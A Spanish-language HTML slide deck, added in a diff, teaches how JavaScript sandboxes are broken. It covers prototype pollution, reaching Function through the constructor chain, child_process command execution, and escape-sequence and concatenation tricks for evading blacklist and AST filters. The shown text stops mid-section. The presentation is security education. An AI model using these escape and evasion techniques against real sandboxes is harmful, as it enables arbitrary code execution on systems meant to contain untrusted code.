@@ -1,0 +1,1874 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>JS Sandbox Escape · Presentación</title>
+<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+<div class="bg">
+  <div class="orb a"></div>
+  <div class="orb b"></div>
+</div>
+
+<div class="stage">
+
+  <!-- ================= HEADER ================= -->
+  <header class="topbar">
+    <div class="brand">
+      <span class="logo">&gt;_</span>
+      <span>JS Sandbox Escape <span class="sub">· presentación</span></span>
+    </div>
+    <span class="section-chip" id="sectionChip">Presentación</span>
+  </header>
+
+  <!-- ================= DECK ================= -->
+  <main class="deck" id="deck" data-dir="next">
+
+    <!-- ---------- 00 · PORTADA ---------- -->
+    <section class="slide cover" data-section="inicio" data-sectitle="Presentación" data-title="Portada">
+      <div class="slide-inner">
+        <span class="cover-badge reveal">◉ Seguridad ofensiva · JavaScript</span>
+        <h1 class="reveal">JS <span class="grad">Sandbox Escape</span></h1>
+        <p class="sub reveal">Cómo se rompen los sandboxes de JavaScript: prototipos, auto-boxing, type&nbsp;confusion, evasión de filtros AST y escapes de los módulos <code>vm</code>, <code>static-eval</code>, <code>safe-eval</code> y <code>vm2</code>.</p>
+        <div class="meta reveal">
+          <span class="pill">Fuente: <b>data.md</b></span>
+          <span class="pill">14 secciones</span>
+          <span class="pill">CVEs: 2017 · 2023 · 2026</span>
+        </div>
+        <div class="reveal" style="display:flex;gap:12px;flex-wrap:wrap">
+          <button class="btn" data-goto-section="intro">Empezar ▸</button>
+          <button class="btn ghost" data-open-toc>índice</button>
+        </div>
+        <div class="hint reveal">
+          <kbd>←</kbd> <kbd>→</kbd> mover diapositivas
+          <span>·</span> <kbd>↑</kbd> <kbd>↓</kbd> desplazar
+          <span>·</span> <kbd>T</kbd> índice
+          <span>·</span> <kbd>F</kbd> pantalla completa
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 01 · AGENDA ---------- -->
+    <section class="slide" data-section="inicio" data-sectitle="Presentación" data-title="Agenda">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">Contenido</span>
+          <h2 class="reveal">Agenda</h2>
+        </header>
+        <div class="grid four reveal" id="agenda">
+          <button class="agenda-card" data-goto-section="intro"><span class="n">01</span><span class="t">Introducción</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="autoboxing"><span class="n">02</span><span class="t">Auto-boxing</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="proto"><span class="n">03</span><span class="t">Cadena de prototipos</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="constructor"><span class="n">04</span><span class="t">La función constructor</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="funciones"><span class="n">05</span><span class="t">Funciones &amp; RCE</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="propiedades"><span class="n">06</span><span class="t">Acceso a propiedades</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="encoding"><span class="n">07</span><span class="t">Encoding en JS</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="ast"><span class="n">08</span><span class="t">AST-Based Filtering</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="typeconf"><span class="n">09</span><span class="t">Type Confusion</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="vm"><span class="n">10</span><span class="t">VM Module Escape</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="staticeval"><span class="n">11</span><span class="t">Static-Eval</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="safeeval"><span class="n">12</span><span class="t">Safe-Eval</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="vm2"><span class="n">13</span><span class="t">VM2 &amp; CVE-2023-32314</span><span class="count"></span></button>
+          <button class="agenda-card" data-goto-section="cierre"><span class="n">14</span><span class="t">Lecciones clave</span><span class="count"></span></button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 01 · INTRODUCCIÓN ================= -->
+
+    <!-- ---------- 02 ---------- -->
+    <section class="slide" data-section="intro" data-sectitle="Introducción" data-title="¿Qué es un sandbox?">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">01 · Introducción</span>
+          <h2 class="reveal">¿Qué es un sandbox?</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <div class="ico">▣</div>
+            <h3>Aislamiento</h3>
+            <p class="big">Un sandbox es un mecanismo de <strong>aislamiento</strong>: se supone que el código malicioso corre en una "caja" de la que <strong>no puede salir</strong>.</p>
+          </div>
+          <div class="card reveal">
+            <div class="ico y">JS</div>
+            <h3>Sandbox en JavaScript</h3>
+            <p class="big">Mecanismo de seguridad que <strong>aisla la ejecución de código</strong>, evitando impactos innecesarios o riesgos de seguridad en otras partes de la aplicación o del sistema. Proporciona un entorno controlado donde el código corre sin afectar el entorno externo.</p>
+          </div>
+        </div>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>En los navegadores</h3>
+            <p>Es el entorno aislado que el navegador ofrece <strong>para cada pestaña</strong>. El código de una pestaña no puede acceder al contenido de otra salvo que ambas sigan la <strong>política del mismo origen</strong> (mismo protocolo, dominio y puerto) o que se permita explícitamente el acceso entre orígenes mediante <strong>CORS</strong>.</p>
+          </div>
+          <div class="card reveal">
+            <h3>Comunicación con el sistema</h3>
+            <p>El código web debe comunicarse con el proceso del kernel del navegador a través de un canal <strong>IPC</strong> (<em>Inter-Process Communication</em>), y ese proceso de comunicación se somete a <strong>comprobaciones de seguridad</strong>.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 03 ---------- -->
+    <section class="slide" data-section="intro" data-sectitle="Introducción" data-title="Casos de uso">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">01 · Introducción</span>
+          <h2 class="reveal">Casos de uso</h2>
+        </header>
+        <p class="lead reveal">Los sandboxes de JavaScript se utilizan en muchos contextos para <strong>aislar y controlar el entorno de ejecución</strong>, garantizando que el código corra en un entorno seguro y restringido:</p>
+        <div class="grid three">
+          <div class="card reveal"><div class="ico">🌐</div><h3>Aislamiento del navegador</h3><p>Evaluación de scripts en aplicaciones móviles (como Android).</p></div>
+          <div class="card reveal"><div class="ico y">🧩</div><h3>Plugins</h3><p>Cuando una aplicación web necesita cargar y ejecutar plugins o scripts de terceros.</p></div>
+          <div class="card reveal"><div class="ico v">⌨</div><h3>Playground</h3><p>Editores de código en línea.</p></div>
+          <div class="card reveal"><div class="ico">🔌</div><h3>JSONP</h3><p>Al analizar respuestas JSONP desde un servidor: si los datos no son de confianza, el sandbox los analiza y recupera de forma segura.</p></div>
+          <div class="card reveal"><div class="ico r">🤖</div><h3>AI</h3><p>Casos donde la AI interpreta o ejecuta código JS proveniente de fuentes externas (no confiables).</p></div>
+          <div class="card danger reveal"><div class="ico r">!</div><h3>En la práctica…</h3><p>El sandboxing en JavaScript es <strong>extremadamente difícil</strong>.</p></div>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">Por qué es tan difícil</span>
+          <span>La naturaleza <strong>dinámica</strong> del lenguaje · su herencia basada en <strong>prototipos</strong> · la forma en que cada valor está conectado a través de una <strong>cadena de objetos</strong> hacen posible alcanzar primitivas poderosas desde puntos de partida aparentemente inofensivos.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 04 ---------- -->
+    <section class="slide" data-section="intro" data-sectitle="Introducción" data-title="Tipos de sandbox">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">01 · Introducción</span>
+          <h2 class="reveal">Tipos de sandbox</h2>
+        </header>
+        <div class="grid three">
+          <div class="card cyan reveal">
+            <div class="card-head"><div class="ico">&lt;/&gt;</div><h3>Nivel navegador</h3></div>
+            <p>Atributo <code>sandbox</code> de un <code>&lt;iframe&gt;</code>. Si se configuran mal las directivas (<code>allow-scripts</code> + <code>allow-same-origin</code>), el aislamiento se anula y el iframe puede acceder al DOM del padre y <strong>eliminar su propia restricción</strong> con <code>removeAttribute('sandbox')</code>.</p>
+          </div>
+          <div class="card accent reveal">
+            <div class="card-head"><div class="ico y">▤</div><h3>Nivel librería</h3></div>
+            <p>Bibliotecas como <code>vm2</code>, <code>SandboxJS</code> o <code>@nyariv/sandboxjs</code> intentan aislar el código bloqueando constructores peligrosos (<code>Function</code>, <code>eval</code>) o el acceso a propiedades sensibles como <code>__proto__</code>.</p>
+          </div>
+          <div class="card violet reveal">
+            <div class="card-head"><div class="ico v">⚙</div><h3>Nivel motor (V8)</h3></div>
+            <p>El <em>V8 heap sandbox</em> separa la memoria del heap en dos regiones para que el código no confiable no pueda corromper punteros a objetos críticos del sistema.</p>
+          </div>
+        </div>
+        <div class="callout warn reveal">
+          <span class="tag">El bypass</span>
+          <span>Ocurre cuando el código no confiable encuentra una <strong>vía indirecta</strong> para sortear esas protecciones. Toda esta presentación es la historia de esas vías indirectas.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 02 · AUTO BOXING ================= -->
+
+    <!-- ---------- 05 ---------- -->
+    <section class="slide" data-section="autoboxing" data-sectitle="Auto-boxing" data-title="Primitivos vs objetos">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">02 · Auto-boxing</span>
+          <h2 class="reveal">Dos grandes categorías en JS</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>Primitivos <span style="color:var(--muted);font-weight:500">(7 tipos)</span></h3>
+<pre data-lang="js"><code>typeof undefined;   // "undefined"   ← primitivo
+typeof null;        // "object"      ← ¡bug histórico! pero es primitivo
+typeof true;        // "boolean"     ← primitivo
+typeof 42;          // "number"      ← primitivo
+typeof 10n;         // "bigint"      ← primitivo
+typeof "hola";      // "string"      ← primitivo
+typeof Symbol();    // "symbol"      ← primitivo</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Objetos <span style="color:var(--muted);font-weight:500">(todo lo demás)</span></h3>
+<pre data-lang="js"><code>typeof {};              // "object"    ← objeto
+typeof [];              // "object"    ← objeto (array)
+typeof function(){};    // "function"  ← objeto (función)
+typeof new Date();      // "object"    ← objeto
+typeof /regex/;         // "object"    ← objeto
+typeof new Map();       // "object"    ← objeto
+typeof new Set();       // "object"    ← objeto
+typeof Promise.resolve(); // "object"   ← objeto</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 06 ---------- -->
+    <section class="slide" data-section="autoboxing" data-sectitle="Auto-boxing" data-title="La paradoja y el auto-boxing">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">02 · Auto-boxing</span>
+          <h2 class="reveal">La paradoja del primitivo con métodos</h2>
+        </header>
+        <div class="quote reveal">Si los primitivos no son objetos, <strong>¿cómo tienen propiedades y métodos?</strong></div>
+        <pre data-lang="js" class="reveal"><code>"hola".length;        // 5      ← ¿cómo, si "hola" es primitivo?
+"hola".toUpperCase(); // "HOLA" ← ¡tiene métodos!
+(42).toFixed(2);      // "42.00"
+true.toString();      // "true"</code></pre>
+        <div class="card accent reveal">
+          <h3>Respuesta: <em>auto-boxing</em> (boxing automático)</h3>
+          <p class="big">Cuando accedes a una propiedad de un primitivo, JavaScript <strong>temporalmente</strong> lo envuelve en un objeto wrapper:</p>
+        </div>
+        <ol class="steps reveal">
+          <li>Crea un <code>String</code> temporal: <code>new String("hola")</code></li>
+          <li>Lee <code>.length</code> de ese wrapper (vía <code>String.prototype</code>)</li>
+          <li>Descarta el wrapper</li>
+          <li>Devuelve el valor</li>
+        </ol>
+      </div>
+    </section>
+
+    <!-- ================= 03 · CADENA DE PROTOTIPOS ================= -->
+
+    <!-- ---------- 07 ---------- -->
+    <section class="slide" data-section="proto" data-sectitle="Cadena de prototipos" data-title="El ADN de JavaScript">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">03 · Cadena de prototipos</span>
+          <h2 class="reveal">El ADN de JavaScript</h2>
+        </header>
+        <p class="lead reveal">Casi todo es un objeto. Cada objeto tiene un enlace interno a otro objeto llamado su <strong>prototipo</strong> (<code>[[Prototype]]</code>). Ese prototipo tiene el suyo, y así sucesivamente hasta llegar a <strong><code>null</code></strong>: esa es la <strong>cadena de prototipos</strong>.</p>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Búsqueda de una propiedad</h3>
+            <ol class="steps">
+              <li><strong>Búsqueda propia:</strong> ¿existe directamente en el objeto? Si sí, se devuelve.</li>
+              <li><strong>Búsqueda en el prototipo:</strong> si no, mira en su <code>[[Prototype]]</code>.</li>
+              <li><strong>Búsqueda recursiva:</strong> sigue subiendo <code>[[Prototype]].[[Prototype]]…</code> hasta encontrarla o llegar a <code>null</code>.</li>
+            </ol>
+          </div>
+          <div class="card cyan reveal">
+            <h3>Ejemplo</h3>
+<pre data-lang="js"><code>const animal = { respira: true };
+const perro = Object.create(animal); // perro.[[Prototype]] es animal
+perro.ladra = true;
+
+console.log(perro.ladra);   // true (propio)
+console.log(perro.respira); // true (heredado de animal)
+console.log(perro.vuela);   // undefined (no está en la cadena)</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 08 ---------- -->
+    <section class="slide" data-section="proto" data-sectitle="Cadena de prototipos" data-title="Shadowing">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">03 · Cadena de prototipos</span>
+          <h2 class="reveal">Shadowing</h2>
+        </header>
+        <p class="lead reveal">Si defines una propiedad en un objeto con el <strong>mismo nombre</strong> que una propiedad en su prototipo, estás haciendo <strong>Shadowing</strong>: la propiedad propia gana, pero <strong>el prototipo no cambia</strong>.</p>
+        <div class="grid two">
+          <div class="card reveal">
+<pre data-lang="js"><code>const animal = { sonido: "Genérico" };
+const perro = Object.create(animal);
+perro.sonido = "Guau"; // Shadowing
+
+console.log(perro.sonido);  // "Guau" (propio, gana)
+console.log(animal.sonido); // "Genérico" (el prototipo no cambia)</code></pre>
+          </div>
+          <div class="card reveal">
+            <h3>Qué observar</h3>
+            <ul class="clean">
+              <li><strong>Own property:</strong> <code>perro.sonido</code> → <code>"Guau"</code></li>
+              <li><strong>Prototipo intacto:</strong> <code>animal.sonido</code> → <code>"Genérico"</code></li>
+              <li>El shadowing es <strong>local a la instancia</strong>: los demás objetos que heredan del mismo prototipo no se enteran.</li>
+              <li>Esa asimetría es justo lo que convierte al <strong>prototype pollution</strong> en un problema global…</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 09 ---------- -->
+    <section class="slide" data-section="proto" data-sectitle="Cadena de prototipos" data-title="Prototype Pollution">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">03 · Cadena de prototipos</span>
+          <h2 class="reveal">Prototype Pollution</h2>
+        </header>
+        <div class="card danger reveal">
+          <h3>¿Qué es?</h3>
+          <p class="big">Vulnerabilidad que ocurre cuando un atacante logra <strong style="color:var(--danger)">modificar el prototipo base de todos los objetos</strong>, generalmente <code>Object.prototype</code>.</p>
+          <p><strong>¿Por qué es grave?</strong> Si contaminas <code>Object.prototype</code>, <strong>todos</strong> los objetos del programa (que heredan de él) se verán afectados. Es como <em>envenenar el agua de la que beben todos</em>.</p>
+        </div>
+        <pre data-lang="js" class="reveal"><code>function Usuario(nombre) {
+  this.nombre = nombre;
+}
+
+Usuario.prototype.activo = true;
+
+const u1 = new Usuario("Carlos");
+const u2 = new Usuario("María");
+
+console.log(u1.activo); // true (del prototipo)
+console.log(u2.activo); // true (del prototipo)
+
+// Shadowing accidental sobre la instancia
+u1.activo = false;
+
+console.log(u1.activo); // false (propia)
+console.log(u2.activo); // true  (sigue viendo el prototipo)</code></pre>
+      </div>
+    </section>
+
+    <!-- ---------- 10 ---------- -->
+    <section class="slide" data-section="proto" data-sectitle="Cadena de prototipos" data-title="¿Cómo ocurre?">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">03 · Cadena de prototipos</span>
+          <h2 class="reveal">¿Cómo ocurre?</h2>
+        </header>
+        <p class="lead reveal">Sucede comúnmente cuando el código usa funciones como <code>merge</code> o <code>clone</code> con <strong>entradas controladas por el usuario</strong> (JSON) <strong>sin validar claves peligrosas</strong> como <code>__proto__</code> o <code>constructor.prototype</code>.</p>
+        <div class="grid two">
+          <div class="card danger reveal">
+            <h3>El JSON del atacante</h3>
+<pre data-lang="js"><code>// El atacante envía este JSON malicioso
+const maliciousJSON = JSON.parse(
+  '{"__proto__": {"isAdmin": true}}'
+);
+
+// Una función merge ingenua lo fusiona
+function merge(target, source) {
+    for (let key in source) {
+        if (typeof source[key] === 'object') {
+            target[key] = merge(target[key] || {}, source[key]);
+        } else {
+            target[key] = source[key];
+        }
+    }
+    return target;
+}
+merge({}, maliciousJSON);</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>El resultado</h3>
+<pre data-lang="js"><code>// ¡Ahora TODOS los objetos son admin!
+console.log({}.isAdmin); // true</code></pre>
+            <div class="callout danger">
+              <span class="tag">Impacto</span>
+              <span>La clave <code>__proto__</code> de JSON.parse no crea una propiedad normal: dispara la setter del prototipo y <strong>escribe en <code>Object.prototype</code></strong>. A partir de ahí, cualquier objeto del programa hereda <code>isAdmin: true</code>.</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 04 · LA FUNCIÓN CONSTRUCTOR ================= -->
+
+    <!-- ---------- 11 ---------- -->
+    <section class="slide" data-section="constructor" data-sectitle="La función constructor" data-title="La propiedad constructor">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">04 · La función constructor</span>
+          <h2 class="reveal">La propiedad <code>constructor</code></h2>
+        </header>
+        <p class="lead reveal">En JavaScript, <code>constructor</code> es una referencia a la <strong>función constructora o clase</strong> que creó el objeto actual. Casi todos los objetos la heredan de su prototipo para saber qué <em>"molde"</em> dio origen a esa instancia.</p>
+        <div class="grid two">
+          <div class="card reveal">
+<pre data-lang="js"><code>const obj = {};
+console.log(obj.constructor === Object); // true
+
+const arr = [1, 2, 3];
+console.log(arr.constructor === Array); // true</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>El caso del string vacío</h3>
+            <p>Cuando escribes <code>""</code>, JavaScript crea un string <strong>primitivo</strong>. Al acceder a <code>.constructor</code> se observa que es una <strong>función <code>String</code></strong> (por los paréntesis) y no una "clase string" como tal:</p>
+<pre data-lang="js"><code>typeof "".constructor   // "function"
+"".constructor          // [Function: String]
+"".constructor === String // true</code></pre>
+            <p>Esto se debe al <strong>auto-boxing</strong>.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 12 ---------- -->
+    <section class="slide" data-section="constructor" data-sectitle="La función constructor" data-title="¿Por qué String es función?">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">04 · La función constructor</span>
+          <h2 class="reveal">¿Por qué <code>String</code> es una función y no una "clase"?</h2>
+        </header>
+        <p class="lead reveal">Porque en JavaScript <strong>no existe un tipo <code>class</code> separado a nivel de valor</strong>: internamente el motor lo trata <strong>como una función</strong>.</p>
+        <div class="card reveal">
+          <h3>A través del auto-boxing la cadena queda así:</h3>
+          <div class="chain">
+            <span class="node hot">""</span><span class="arrow">→</span>
+            <span class="node">new String("")</span><span class="arrow">→</span>
+            <span class="node">function String(valor){ … }</span><span class="arrow">→</span>
+            <span class="node hot">Function</span>
+          </div>
+        </div>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>1 · Una cadena es una función String</h3>
+<pre data-lang="js"><code>""  →  new String("")</code></pre>
+            <p>El primitivo se envuelve temporalmente en su wrapper.</p>
+          </div>
+          <div class="card cyan reveal">
+            <h3>2 · Una función String es una función de JS</h3>
+<pre data-lang="js"><code>new String("")  →  function String(valor){ ... }</code></pre>
+            <p>Y consultando <strong>recursivamente la cadena prototipo</strong>, esa función también sigue siendo una función:</p>
+<pre data-lang="js"><code>String.constructor === Function  // true</code></pre>
+          </div>
+        </div>
+        <div class="callout danger reveal">
+          <span class="tag">La semilla del escape</span>
+          <span>Todo valor del lenguaje —hasta el <code>""</code> más inofensivo— puede caminar por su cadena de prototipos hasta llegar a <code>Function</code>, y <code>Function("código")</code> <strong>ejecuta código arbitrario</strong>. Los sandboxes existen para cortar exactamente ese camino.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 05 · FUNCIONES ================= -->
+
+    <!-- ---------- 13 ---------- -->
+    <section class="slide" data-section="funciones" data-sectitle="Funciones &amp; RCE" data-title="Funciones que ejecutan código">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">05 · Funciones</span>
+          <h2 class="reveal">Funciones que ejecutan código JS</h2>
+        </header>
+        <p class="lead reveal">Las siguientes funciones, entre otras, <strong>permiten ejecutar código JS</strong>: cualquiera de ellas es una vía de ejecución si logras invocarla desde donde no debes:</p>
+<pre data-lang="js" class="reveal"><code>setTimeout(() => console.log("hola"), 1000); // tras 1s
+
+setInterval(() => console.log("tick"), 500); // cada 0.5s
+
+queueMicrotask(() => console.log("micro")); // antes que setTimeout
+
+requestIdleCallback(() => console.log("idle"));
+
+setImmediate(() => console.log("immediate"));
+
+process.nextTick(() => console.log("nextTick")); // solo nodejs
+
+new MutationObserver(() => console.log("cambió")).observe(el, {childList:true});
+
+new Function("console.log('dinámico')")();
+
+eval("console.log('dinámico')")</code></pre>
+        <div class="grid three">
+          <div class="card reveal"><div class="ico">⏱</div><h3>Temporizadores</h3><p><code>setTimeout</code>, <code>setInterval</code>, <code>setImmediate</code>, <code>queueMicrotask</code>, <code>process.nextTick</code>.</p></div>
+          <div class="card reveal"><div class="ico y">👁</div><h3>Observadores</h3><p><code>requestIdleCallback</code>, <code>MutationObserver</code>: reciben callbacks que se ejecutan después.</p></div>
+          <div class="card reveal"><div class="ico r">⚡</div><h3>Evaluación directa</h3><p><code>new Function(…)</code> y <code>eval(…)</code>: construyen y ejecutan código en tiempo de ejecución.</p></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 14 ---------- -->
+    <section class="slide" data-section="funciones" data-sectitle="Funciones &amp; RCE" data-title="RCE en Node.js">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">05 · RCE (Node.js)</span>
+          <h2 class="reveal">Ejecución remota de comandos en Node</h2>
+        </header>
+        <p class="lead reveal">Formas de lograr ejecutar comandos del sistema desde JavaScript — el objetivo final de casi todos estos escapes:</p>
+<pre data-lang="js" class="reveal"><code>// Síncrono, devuelve string
+require('child_process').execSync('/usr/local/bin/score xxx').toString();
+
+// Asíncrono con callback
+require('child_process').exec('uname -a', (e, out) => console.log(out))
+
+// execFile (sin shell, más seguro)
+require('child_process').execFileSync('/usr/bin/whoami').toString().trim()
+
+// spawn síncrono, captura stdout
+require('child_process').spawnSync('echo', ['hola']).stdout.toString().trim()
+
+// spawn asíncrono con stream
+require('child_process').spawn('ping', ['-c', '1', '8.8.8.8']).stdout.on('data', d => process.stdout.write(d))</code></pre>
+        <div class="grid three">
+          <div class="card reveal"><h3><code>execSync</code> / <code>exec</code></h3><p>Pasan por un shell: el más cómodo para el atacante, el más peligroso para la víctima.</p></div>
+          <div class="card reveal"><h3><code>execFile</code> / <code>spawnSync</code></h3><p>Sin shell: ejecutan el binario directamente con argumentos en array.</p></div>
+          <div class="card reveal"><h3><code>spawn</code></h3><p>Stream asíncrono: sirve para leer stdout en vivo (<code>.on('data')</code>).</p></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 06 · ACCESO A PROPIEDADES ================= -->
+
+    <!-- ---------- 15 ---------- -->
+    <section class="slide" data-section="propiedades" data-sectitle="Acceso a propiedades" data-title="Notación punto y corchetes">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">06 · Acceso a propiedades en JS</span>
+          <h2 class="reveal">Notación punto vs corchetes</h2>
+        </header>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Las dos formas</h3>
+<pre data-lang="js"><code>obj.property
+
+obj["property"]</code></pre>
+          </div>
+          <div class="card accent reveal">
+            <h3>Los corchetes aceptan expresiones</h3>
+<pre data-lang="js"><code>var aux = "prop" + "erty"
+obj[aux]</code></pre>
+            <div class="callout warn">
+              <span class="tag">Por qué importa</span>
+              <span>Esto ayuda a <strong>evadir validaciones de blacklist</strong>: si el filtro busca la cadena literal <code>constructor</code>, <code>obj["con"+"structor"]</code> nunca aparece como tal en el texto fuente.</span>
+            </div>
+          </div>
+        </div>
+        <div class="chain reveal">
+          <span class="node">obj.constructor</span>
+          <span class="arrow">→</span>
+          <span class="node">obj["constructor"]</span>
+          <span class="arrow">→</span>
+          <span class="node hot">obj["con" + "structor"]</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 07 · ENCODING ================= -->
+
+    <!-- ---------- 16 ---------- -->
+    <section class="slide" data-section="encoding" data-sectitle="Encoding en JS" data-title="Encoding en JavaScript">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">07 · Encoding</span>
+          <h2 class="reveal">Encoding en JS</h2>
+        </header>
+        <p class="lead reveal">JavaScript admite <strong>múltiples formas de representar el mismo valor</strong> de una cadena en el código fuente: <strong>el motor ve el valor en tiempo de ejecución</strong>.</p>
+<pre data-lang="js" class="reveal"><code>// Hexadecimal escape
+"\x70\x72\x6f\x63\x65\x73\x73"
+
+// Unicode escape:
+"p\u0072\u006f\u0063\u0065\u0073\u0073"
+
+// ES6 Unicode escape:
+"p\u{72}\u{6f}\u{63}\u{65}\u{73}\u{73}"</code></pre>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <h3>La observación clave</h3>
+            <p class="big">Todos estos producen <strong>exactamente la misma cadena</strong> en tiempo de ejecución. Pero <strong>ninguno</strong> contiene la palabra clave original como subcadena legible en el texto de origen.</p>
+          </div>
+          <div class="card danger reveal">
+            <h3>Uso: evadir filtros</h3>
+            <p>Ayuda a evadir filtros con <em>blacklist</em> y expresiones regulares:</p>
+<pre data-lang="js"><code>global["\x70rocess"]   // → global["process"]</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= 08 · AST-BASED FILTERING ================= -->
+
+    <!-- ---------- 17 ---------- -->
+    <section class="slide" data-section="ast" data-sectitle="AST-Based Filtering" data-title="Filtrado basado en AST">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">08 · AST-Based Filtering</span>
+          <h2 class="reveal">Filtrado basado en AST</h2>
+        </header>
+        <div class="grid two">
+          <div class="card cyan reveal">
+            <div class="ico">⌂</div>
+            <h3>¿Qué es?</h3>
+            <p class="big">El filtrado AST (<em>Abstract Syntax Tree</em>) analiza la <strong>estructura</strong> del código en lugar de su texto. El sandbox convierte tu código en un árbol donde cada nodo representa una operación (llamada, asignación, acceso a propiedad…) y aplica reglas de seguridad sobre los nodos.</p>
+          </div>
+          <div class="card accent reveal">
+            <div class="ico y">⇄</div>
+            <h3>La estrategia del atacante</h3>
+            <p class="big">No busca <strong>ocultar</strong> palabras clave, sino realizar la <strong>misma operación semántica</strong> (como acceder a <code>constructor</code>) generando una <strong>estructura de árbol diferente</strong> que el filtro no tenga en su lista negra.</p>
+          </div>
+        </div>
+        <div class="card danger reveal">
+          <h3>Ejemplo de regla de filtro</h3>
+          <p>A diferencia de una regex que busca la cadena <code>".constructor"</code>, un filtro AST puede bloquear cualquier nodo de tipo <code>MemberExpression</code> cuyo nombre de propiedad sea <code>constructor</code>:</p>
+<pre data-lang="js"><code>// Regla: bloquear MemberExpression con property.name === "constructor"
+"" .constructor .constructor ("return 'hola'")()</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 18 ---------- -->
+    <section class="slide" data-section="ast" data-sectitle="AST-Based Filtering" data-title="El payload y su AST">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">08 · AST-Based Filtering</span>
+          <h2 class="reveal">El payload y su árbol AST</h2>
+        </header>
+        <p class="lead reveal">Con un parser AST como <strong>babel</strong> o <strong>acorn</strong> (comunes en sandboxes), este payload:</p>
+        <pre data-lang="js" class="reveal"><code>"".constructor.constructor("return 'hola'")()</code></pre>
+        <div class="grid two">
+          <div class="card reveal">
+            <h3>Se evalúa así</h3>
+<pre data-lang="js" class="tall"><code>// Llamada a función (CallExpression)
+{
+  "type": "CallExpression",
+  "callee": {
+    // Acceso a propiedad (MemberExpression): .constructor
+    "type": "MemberExpression",
+    "object": {
+      // Acceso a propiedad (MemberExpression): .constructor
+      "type": "MemberExpression",
+      "object": {
+        "type": "Literal",
+        "value": "" // El string vacío
+      },
+      "property": {
+        "type": "Identifier",
+        "name": "constructor"
+      }
+    },
+    "property": {
+      "type": "Identifier",
+      "name": "constructor"
+    }
+  },
+  "arguments": [
+    {
+      "type": "Literal",
+      "value": "return 'hola'"
+    }
+  ]
+}</code></pre>
+          </div>
+          <div class="card danger reveal">
+            <h3>Lo que ve el filtro</h3>
+            <p class="big">El AST tiene <strong>dos <code>MemberExpression</code></strong> con <strong><code>Identifier: "constructor"</code></strong>.</p>
+            <div class="callout danger">
+              <span class="tag">Veredicto del filtro</span>
+              <span>Bloqueado: el árbol contiene los nodos exactos de la lista negra.</span>
+            </div>
+            <p>Para eludirlo hay que cambiar la <strong>forma</strong> del árbol sin cambiar su <strong>semántica</strong>.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ---------- 19 ---------- -->
+    <section class="slide" data-section="ast" data-sectitle="AST-Based Filtering" data-title="Evasión por concatenación">
+      <div class="slide-inner">
+        <header class="slide-head">
+          <span class="kicker reveal">08 · AST-Based Filtering</span>
